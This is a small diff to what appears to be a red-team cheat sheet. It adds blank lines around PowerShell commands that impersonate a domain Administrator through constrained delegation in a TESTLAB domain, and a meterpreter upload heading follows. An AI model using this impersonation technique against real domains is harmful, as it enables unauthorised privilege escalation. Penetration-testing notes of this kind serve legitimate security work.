@@ -8,8 +8,11 @@
 ### Use constrained delegation
 
 `$Null = [Reflection.Assembly]::LoadWithPartialName('System.IdentityModel')`
+
 `$Ident = New-Object System.Security.Principal.WindowsIdentity @('Administrator@TESTLAB.LOCAL')`
+
 `$Context = $Ident.Impersonate()`
+
 `$Context.Undo()`
 
 ### Upload to another host via meterpreter:
